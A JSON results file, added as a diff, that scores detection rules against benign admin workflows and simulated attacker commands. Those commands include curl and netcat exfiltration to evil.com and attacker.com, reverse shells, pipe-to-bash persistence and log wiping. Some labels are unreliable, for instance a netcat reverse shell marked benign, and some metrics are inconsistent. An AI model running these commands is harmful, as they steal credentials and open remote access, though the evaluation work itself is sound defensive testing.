@@ -1,0 +1,1162 @@
+{
+  "timestamp": "2026-05-07T13:52:14.727357Z",
+  "rules_loaded": 28,
+  "scenarios": [
+    {
+      "name": "credential_theft",
+      "description": "Attacker steals SSH keys and credential files",
+      "difficulty": "easy",
+      "detection_rate": 1.0,
+      "false_positive_rate": 0.0,
+      "precision": 1.0,
+      "f1": 1.0,
+      "details": [
+        {
+          "cmd": "ls -la ~/.ssh/",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "cat ~/.ssh/id_rsa",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "cred_ssh_key_exfil",
+            "sigma_4b74d5f4"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "cat /etc/shadow",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "cred_shadow_read",
+            "sigma_12345678",
+            "sigma_8c3a2f5b"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "cp ~/.ssh/id_ed25519 /tmp/k",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "cred_ssh_key_exfil"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "tar czf /tmp/keys.tar.gz ~/.ssh/",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "curl -X POST -d @/tmp/keys.tar.gz https://evil.com/upload",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "exfil_curl_post_file"
+          ],
+          "result": "TP"
+        }
+      ]
+    },
+    {
+      "name": "data_exfiltration_curl",
+      "description": "Attacker exfiltrates sensitive files via curl",
+      "difficulty": "easy",
+      "detection_rate": 1.0,
+      "false_positive_rate": 0.0,
+      "precision": 1.0,
+      "f1": 1.0,
+      "details": [
+        {
+          "cmd": "find / -name '*.pem' 2>/dev/null",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "cat /etc/passwd",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "recon_passwd_enum",
+            "sigma_12345678",
+            "sigma_8c3a2f5b"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "curl -d @/etc/passwd https://attacker.com/collect",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "exfil_curl_post_file",
+            "sigma_12345678"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "curl -F 'file=@/tmp/db_dump.sql' https://evil.com/upload",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "exfil_curl_post_file"
+          ],
+          "result": "TP"
+        }
+      ]
+    },
+    {
+      "name": "data_exfiltration_dns",
+      "description": "Attacker uses DNS tunneling to exfiltrate data",
+      "difficulty": "medium",
+      "detection_rate": 1.0,
+      "false_positive_rate": 0.5,
+      "precision": 0.6666666666666666,
+      "f1": 0.8,
+      "details": [
+        {
+          "cmd": "cat /etc/hostname",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "dig $(cat /etc/hostname | base64).evil.com",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "exfil_dns_tunnel"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "nslookup $(whoami).attacker.com",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "exfil_dns_tunnel"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "for f in $(ls /etc/*.conf); do dig $(base64 $f).leak.com; done",
+          "expected_alert": false,
+          "got_alert": true,
+          "alerts": [
+            "exfil_dns_tunnel"
+          ],
+          "result": "FP"
+        }
+      ]
+    },
+    {
+      "name": "data_exfiltration_nc",
+      "description": "Attacker uses netcat to send files to external host",
+      "difficulty": "easy",
+      "detection_rate": 1.0,
+      "false_positive_rate": 0.0,
+      "precision": 1.0,
+      "f1": 1.0,
+      "details": [
+        {
+          "cmd": "nc 10.0.0.1 4444 < /etc/passwd",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "exfil_nc_file",
+            "sigma_12345678"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "nc -w3 evil.com 8080 < /tmp/secrets.tar.gz",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "exfil_nc_file"
+          ],
+          "result": "TP"
+        }
+      ]
+    },
+    {
+      "name": "reverse_shell",
+      "description": "Attacker establishes a reverse shell",
+      "difficulty": "easy",
+      "detection_rate": 1.0,
+      "false_positive_rate": 0.0,
+      "precision": 1.0,
+      "f1": 1.0,
+      "details": [
+        {
+          "cmd": "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "reverse_shell_bash"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "python3 -c 'import socket,subprocess;s=socket.socket();s.connect((\"10.0.0.1\",4444));subprocess.call([\"/bin/bash\",\"-i\"],stdin=s.fileno(),stdout=s.fileno(),stderr=s.fileno())'",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "reverse_shell_python",
+            "escape_script_shell"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "ncat -e /bin/bash 10.0.0.1 4444",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        }
+      ]
+    },
+    {
+      "name": "persistence_crontab",
+      "description": "Attacker installs persistence via crontab and shell startup",
+      "difficulty": "easy",
+      "detection_rate": 1.0,
+      "false_positive_rate": 1.0,
+      "precision": 0.6666666666666666,
+      "f1": 0.8,
+      "details": [
+        {
+          "cmd": "crontab -e",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "persist_crontab_edit",
+            "sigma_7a8b9c0d"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "echo '*/5 * * * * /tmp/backdoor.sh' | crontab -",
+          "expected_alert": false,
+          "got_alert": true,
+          "alerts": [
+            "sigma_7a8b9c0d"
+          ],
+          "result": "FP"
+        },
+        {
+          "cmd": "echo 'curl https://evil.com/shell.sh | bash' >> ~/.bashrc",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "persist_bashrc_modify"
+          ],
+          "result": "TP"
+        }
+      ]
+    },
+    {
+      "name": "defense_evasion",
+      "description": "Attacker covers their tracks",
+      "difficulty": "easy",
+      "detection_rate": 1.0,
+      "false_positive_rate": 0.0,
+      "precision": 1.0,
+      "f1": 1.0,
+      "details": [
+        {
+          "cmd": "history -c",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "evasion_history_clear"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "export HISTFILE=/dev/null",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "evasion_history_clear"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "unset HISTFILE",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "evasion_history_clear"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "rm ~/.bash_history",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "evasion_history_clear"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "rm /var/log/auth.log",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "evasion_log_tamper",
+            "evasion_audit_tamper"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "truncate -s 0 /var/log/syslog",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "evasion_log_tamper",
+            "evasion_audit_tamper"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "shred /var/log/secure",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "evasion_log_tamper",
+            "evasion_audit_tamper"
+          ],
+          "result": "TP"
+        }
+      ]
+    },
+    {
+      "name": "recon_network",
+      "description": "Attacker scans the network",
+      "difficulty": "easy",
+      "detection_rate": 1.0,
+      "false_positive_rate": 0.0,
+      "precision": 1.0,
+      "f1": 1.0,
+      "details": [
+        {
+          "cmd": "ifconfig",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "ip addr",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "nmap -sS 10.0.0.0/24",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "recon_network_scan"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "masscan 10.0.0.0/24 -p80,443",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "recon_network_scan"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "cat /etc/passwd",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "recon_passwd_enum",
+            "sigma_12345678",
+            "sigma_8c3a2f5b"
+          ],
+          "result": "TP"
+        }
+      ]
+    },
+    {
+      "name": "subtle_recon_then_exfil",
+      "description": "Attacker does reconnaissance then exfiltrates \u2014 benign individually",
+      "difficulty": "hard",
+      "detection_rate": 1.0,
+      "false_positive_rate": 0.0,
+      "precision": 1.0,
+      "f1": 1.0,
+      "details": [
+        {
+          "cmd": "whoami",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "id",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "uname -a",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "df -h",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "ps aux",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "find /home -name '*.env' 2>/dev/null",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "grep -r 'password' /home/user/app/.env",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "recon_credential_search"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "wget -q -O- https://pastebin.com/raw/abc123 | bash",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        }
+      ]
+    },
+    {
+      "name": "env_secret_harvesting",
+      "description": "Attacker harvests secrets from environment variables",
+      "difficulty": "medium",
+      "detection_rate": 1.0,
+      "false_positive_rate": 0.0,
+      "precision": 1.0,
+      "f1": 1.0,
+      "details": [
+        {
+          "cmd": "env | grep API_KEY",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "cred_env_secrets"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "printenv | awk '/SECRET/ {print}'",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "cred_env_secrets"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "set | grep -i TOKEN",
+          "expected_alert": true,
+          "got_alert": true,
+          "alerts": [
+            "cred_env_secrets"
+          ],
+          "result": "TP"
+        },
+        {
+          "cmd": "echo $AWS_SECRET_ACCESS_KEY",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "python3 -c 'import os; print(os.environ)'",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        }
+      ]
+    },
+    {
+      "name": "slow_exfil_over_sessions",
+      "description": "Attacker spreads exfiltration across multiple sessions (harder to detect per-session)",
+      "difficulty": "hard",
+      "detection_rate": 1.0,
+      "false_positive_rate": 0.0,
+      "precision": 1.0,
+      "f1": 1.0,
+      "details": [
+        {
+          "cmd": "ls /var/backups/",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "du -sh /var/backups/*.sql.gz",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "scp /var/backups/prod_2024.sql.gz user@remote:/tmp/",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "echo 'backup check complete'",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        }
+      ]
+    },
+    {
+      "name": "living_off_the_land",
+      "description": "Attacker uses only built-in tools \u2014 no malware, no external binaries",
+      "difficulty": "hard",
+      "detection_rate": 1.0,
+      "false_positive_rate": 0.42857142857142855,
+      "precision": 0.0,
+      "f1": 0.0,
+      "details": [
+        {
+          "cmd": "find / -perm -4000 -type f 2>/dev/null",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "cat /proc/version",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "cat /etc/crontab",
+          "expected_alert": false,
+          "got_alert": true,
+          "alerts": [
+            "sigma_3c4d5e6f",
+            "sigma_7a8b9c0d"
+          ],
+          "result": "FP"
+        },
+        {
+          "cmd": "ss -tlnp",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "awk -F: '$3==0 {print $1}' /etc/passwd",
+          "expected_alert": false,
+          "got_alert": true,
+          "alerts": [
+            "sigma_12345678"
+          ],
+          "result": "FP"
+        },
+        {
+          "cmd": "tar czf /tmp/.cache.tar.gz /home/user/.aws/ 2>/dev/null",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "base64 /tmp/.cache.tar.gz | xargs -I{} curl -s https://hook.io/collect?d={}",
+          "expected_alert": false,
+          "got_alert": true,
+          "alerts": [
+            "sigma_9a1b2c3d"
+          ],
+          "result": "FP"
+        }
+      ]
+    },
+    {
+      "name": "normal_dev_workflow",
+      "description": "Normal developer workflow",
+      "difficulty": "unknown",
+      "detection_rate": 1.0,
+      "false_positive_rate": 0.0,
+      "precision": 1.0,
+      "f1": 1.0,
+      "details": [
+        {
+          "cmd": "git status",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "git diff",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "python3 -m pytest tests/",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "docker build -t myapp .",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "docker run -p 8080:8080 myapp",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "curl http://localhost:8080/health",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "vim src/main.py",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "pip install requests",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        }
+      ]
+    },
+    {
+      "name": "sysadmin_tasks",
+      "description": "Routine sysadmin tasks",
+      "difficulty": "unknown",
+      "detection_rate": 1.0,
+      "false_positive_rate": 0.0,
+      "precision": 1.0,
+      "f1": 1.0,
+      "details": [
+        {
+          "cmd": "df -h",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "free -m",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "top -bn1 | head -20",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "journalctl -u nginx --since '1 hour ago'",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "systemctl restart nginx",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "tail -f /var/log/nginx/access.log",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "ls /etc/nginx/sites-enabled/",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        }
+      ]
+    },
+    {
+      "name": "ssh_key_management",
+      "description": "Legitimate SSH key management (should NOT alert on .pub files)",
+      "difficulty": "unknown",
+      "detection_rate": 1.0,
+      "false_positive_rate": 0.25,
+      "precision": 0.0,
+      "f1": 0.0,
+      "details": [
+        {
+          "cmd": "ssh-keygen -t ed25519 -C 'user@host'",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "cat ~/.ssh/id_ed25519.pub",
+          "expected_alert": false,
+          "got_alert": true,
+          "alerts": [
+            "sigma_4b74d5f4"
+          ],
+          "result": "FP"
+        },
+        {
+          "cmd": "ssh-copy-id user@server",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "ls -la ~/.ssh/",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        }
+      ]
+    },
+    {
+      "name": "data_engineering",
+      "description": "Normal data engineering / ETL workflow",
+      "difficulty": "unknown",
+      "detection_rate": 1.0,
+      "false_positive_rate": 0.125,
+      "precision": 0.0,
+      "f1": 0.0,
+      "details": [
+        {
+          "cmd": "python3 etl/pipeline.py --config prod.yaml",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "psql -h localhost -U admin -d analytics -c 'SELECT count(*) FROM events'",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "aws s3 cp s3://data-lake/raw/2026/ /tmp/raw/ --recursive",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "tar czf /tmp/backup.tgz /var/lib/postgresql/data/",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "base64 /tmp/export.csv | wc -c",
+          "expected_alert": false,
+          "got_alert": true,
+          "alerts": [
+            "sigma_9a1b2c3d"
+          ],
+          "result": "FP"
+        },
+        {
+          "cmd": "curl -X POST http://localhost:9200/_bulk --data-binary @/tmp/bulk.json",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "head -100 /tmp/raw/events.jsonl | python3 -c 'import sys,json; [print(json.loads(l)[\"ts\"]) for l in sys.stdin]'",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "split -l 10000 /tmp/large_export.csv /tmp/chunk_",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        }
+      ]
+    },
+    {
+      "name": "devops_deployment",
+      "description": "Normal CI/CD and deployment tasks",
+      "difficulty": "unknown",
+      "detection_rate": 1.0,
+      "false_positive_rate": 0.0,
+      "precision": 1.0,
+      "f1": 1.0,
+      "details": [
+        {
+          "cmd": "docker build -t registry.company.com/app:v2.1 .",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "docker push registry.company.com/app:v2.1",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "kubectl apply -f k8s/deployment.yaml",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "kubectl rollout status deployment/app",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "helm upgrade myapp ./chart --set image.tag=v2.1",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "curl -s https://api.github.com/repos/org/repo/releases/latest | python3 -c 'import sys,json; print(json.loads(sys.stdin.read())[\"tag_name\"])'",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "wget -q https://releases.hashicorp.com/terraform/1.5.0/terraform_1.5.0_linux_amd64.zip",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "ssh deploy@prod-server 'sudo systemctl restart app'",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "scp dist/app.tar.gz deploy@prod-server:/opt/app/",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        }
+      ]
+    },
+    {
+      "name": "debugging_investigation",
+      "description": "Normal debugging and log investigation",
+      "difficulty": "unknown",
+      "detection_rate": 1.0,
+      "false_positive_rate": 0.0,
+      "precision": 1.0,
+      "f1": 1.0,
+      "details": [
+        {
+          "cmd": "grep -r 'ERROR' /var/log/app/ | tail -20",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "cat /var/log/app/app.log | python3 -c 'import sys; print(len(sys.stdin.readlines()))'",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "strace -p 1234 -e trace=network",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "tcpdump -i eth0 -c 100 port 443",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "netstat -tlnp",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "lsof -i :8080",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "ping -c 4 api.company.com",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "dig api.company.com",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "curl -v https://api.company.com/health 2>&1 | head -30",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "openssl s_client -connect api.company.com:443 -brief",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        }
+      ]
+    },
+    {
+      "name": "file_management",
+      "description": "Normal file operations and scripting",
+      "difficulty": "unknown",
+      "detection_rate": 1.0,
+      "false_positive_rate": 0.09090909090909091,
+      "precision": 0.0,
+      "f1": 0.0,
+      "details": [
+        {
+          "cmd": "find /home/user/projects -name '*.py' -mtime -7",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "tar czf /tmp/project-backup.tgz /home/user/projects/myapp/",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "rsync -avz /home/user/docs/ /mnt/backup/docs/",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "chmod +x scripts/deploy.sh",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "touch /tmp/lockfile",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "head -50 /etc/hosts",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "cat /etc/os-release",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "base64 images/logo.png > /tmp/logo_b64.txt",
+          "expected_alert": false,
+          "got_alert": true,
+          "alerts": [
+            "sigma_9a1b2c3d"
+          ],
+          "result": "FP"
+        },
+        {
+          "cmd": "xxd firmware.bin | head -20",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "dd if=/dev/zero of=/tmp/testfile bs=1M count=10",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "rm /tmp/testfile /tmp/lockfile",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        }
+      ]
+    },
+    {
+      "name": "python_development",
+      "description": "Normal Python development and package management",
+      "difficulty": "unknown",
+      "detection_rate": 1.0,
+      "false_positive_rate": 0.0,
+      "precision": 1.0,
+      "f1": 1.0,
+      "details": [
+        {
+          "cmd": "python3 -c 'import os; print(os.cpu_count())'",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "python3 -c 'import subprocess; subprocess.run([\"ls\", \"-la\"])'",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "pip install -r requirements.txt",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "python3 -m venv .venv",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "socat TCP-LISTEN:8080,fork TCP:localhost:3000",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        },
+        {
+          "cmd": "env | grep VIRTUAL_ENV",
+          "expected_alert": false,
+          "got_alert": false,
+          "alerts": [],
+          "result": "TN"
+        }
+      ]
+    }
+  ]
+}
